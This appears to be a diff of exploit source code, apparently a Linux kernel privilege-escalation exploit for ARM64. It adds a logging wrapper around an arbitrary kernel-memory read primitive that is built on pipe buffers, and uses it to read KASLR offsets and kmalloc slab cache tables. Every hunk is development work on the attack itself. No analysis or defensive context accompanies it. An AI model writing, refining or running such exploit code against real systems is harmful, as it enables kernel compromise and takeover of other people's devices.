@@ -1062,6 +1062,23 @@ uintptr_t pipe_buf_ops_addr(void) {
   return text_addr(ANON_PIPE_BUF_OPS);
 }
 
+static ssize_t pipe_cache_gate_read(int fd, uintptr_t target, void *out,
+                                    size_t len, const char *label) {
+#if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+  rmg_diag_checkpoint_text("pipe-cache-read-start", target, len, label);
+#endif
+  errno = 0;
+  ssize_t ret = kernel_read_data(fd, target, out, len);
+  int saved_errno = errno;
+#if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+  rmg_diag_checkpoint_text("pipe-cache-read-done",
+                           (unsigned long long)(long long)ret,
+                           (unsigned long long)saved_errno, label);
+#endif
+  errno = saved_errno;
+  return ret;
+}
+
 int pipe_cache_matches(uint64_t slab_cache) {
   if (slab_cache == 0) {
     return 0;
@@ -1078,6 +1095,10 @@ int pipe_cache_matches(uint64_t slab_cache) {
 }
 
 int pipe_reclaim_cache_gate(int fd) {
+#if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+  rmg_diag_checkpoint("pipe-cache-gate-enter", pipebuf_page_base,
+                      (unsigned long long)(long long)fd);
+#endif
   if (!is_direct_ptr(pipebuf_page_base)) {
     return 0;
   }
@@ -1104,14 +1125,14 @@ int pipe_reclaim_cache_gate(int fd) {
   uintptr_t kimage_voffset_canonical =
       kaslr_image_addr(KIMAGE_VOFFSET_IMAGE);
   errno = 0;
-  ssize_t physvirt_offset_ret = kernel_read_data(
+  ssize_t physvirt_offset_ret = pipe_cache_gate_read(
       fd, physvirt_offset_canonical, &physvirt_offset_value,
-      sizeof(physvirt_offset_value));
+      sizeof(physvirt_offset_value), "physvirt-offset");
   int physvirt_offset_errno = errno;
   errno = 0;
-  ssize_t kimage_voffset_ret = kernel_read_data(
+  ssize_t kimage_voffset_ret = pipe_cache_gate_read(
       fd, kimage_voffset_canonical, &kimage_voffset_value,
-      sizeof(kimage_voffset_value));
+      sizeof(kimage_voffset_value), "kimage-voffset");
   int kimage_voffset_errno = errno;
   uintptr_t kmalloc_caches_phys = 0;
   uintptr_t kmalloc_caches_runtime_alias = 0;
@@ -1124,27 +1145,30 @@ int pipe_reclaim_cache_gate(int fd) {
     kmalloc_caches_runtime_alias =
         kmalloc_caches_phys - (uintptr_t)physvirt_offset_value;
     errno = 0;
-    runtime_alias_table_ret = kernel_read_data(
+    runtime_alias_table_ret = pipe_cache_gate_read(
         fd, kmalloc_caches_runtime_alias, runtime_alias_slots,
-        sizeof(runtime_alias_slots));
+        sizeof(runtime_alias_slots), "runtime-alias-table");
     runtime_alias_table_errno = errno;
   }
   int runtime_alias_matches_canonical = 0;
   errno = 0;
   ssize_t alias_word_ret =
-      kernel_read_data(fd, kmalloc_caches, &alias_first, sizeof(alias_first));
+      pipe_cache_gate_read(fd, kmalloc_caches, &alias_first,
+                           sizeof(alias_first), "alias-word");
   int alias_word_errno = errno;
   errno = 0;
-  ssize_t canonical_word_ret = kernel_read_data(
-      fd, kmalloc_caches_canonical, &canonical_first, sizeof(canonical_first));
+  ssize_t canonical_word_ret = pipe_cache_gate_read(
+      fd, kmalloc_caches_canonical, &canonical_first, sizeof(canonical_first),
+      "canonical-word");
   int canonical_word_errno = errno;
   errno = 0;
-  ssize_t alias_table_ret =
-      kernel_read_data(fd, kmalloc_caches, cache_slots, sizeof(cache_slots));
+  ssize_t alias_table_ret = pipe_cache_gate_read(
+      fd, kmalloc_caches, cache_slots, sizeof(cache_slots), "alias-table");
   int alias_table_errno = errno;
   errno = 0;
-  ssize_t canonical_table_ret = kernel_read_data(
-      fd, kmalloc_caches_canonical, canonical_slots, sizeof(canonical_slots));
+  ssize_t canonical_table_ret = pipe_cache_gate_read(
+      fd, kmalloc_caches_canonical, canonical_slots, sizeof(canonical_slots),
+      "canonical-table");
   int canonical_table_errno = errno;
   /* Compare complete snapshots after both reads have completed. */
   runtime_alias_matches_canonical =
